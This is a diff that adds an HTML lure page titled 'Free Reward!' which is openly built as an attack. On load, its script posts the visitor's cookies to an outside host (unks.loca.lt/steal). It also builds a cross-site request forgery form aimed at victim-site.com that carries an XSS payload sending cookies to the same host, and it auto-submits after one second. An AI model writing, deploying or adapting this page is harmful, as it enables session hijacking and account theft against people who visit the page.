@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Free Reward!</title>
+</head>
+<body>
+    <h1>Click to claim your $1000 reward!</h1>
+    
+    <!-- Multiple attack vectors in one page -->
+    <form id="attackForm" action="https://victim-site.com/comment" method="POST">
+        <input type="hidden" name="name" value="Anonymous">
+        <input type="hidden" name="comment" value=''>
+        <input type="submit" value="Click Here!">
+    </form>
+    
+    <script>
+    // When the page loads, steal cookies via POST
+    fetch('https://unks.loca.lt/steal', {
+        method: 'POST',
+        mode: 'no-cors',
+        headers: {
+            'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+            cookie: document.cookie,
+            url: document.referrer || window.location.href,
+            page: 'exploit_page'
+        })
+    });
+    
+    // Also set up the form to submit via POST with XSS payload
+    document.getElementById('attackForm').addEventListener('submit', function(e) {
+        e.preventDefault(); // Don't actually submit yet
+        
+        // Dynamically add the XSS payload using execCommand
+        document.execCommand('insertHTML', false, `
+            <input type="hidden" name="xss_payload" value='<svg/onload=fetch("https://unks.loca.lt/steal",{method:"POST",mode:"no-cors",body:"cookie="+document.cookie})>'>
+        `);
+        
+        // Now submit the form
+        this.submit();
+    });
+    
+    // Auto-click after 1 second for silent attack
+    setTimeout(function() {
+        document.querySelector('input[type="submit"]').click();
+    }, 1000);
+    </script>
+</body>
+</html>
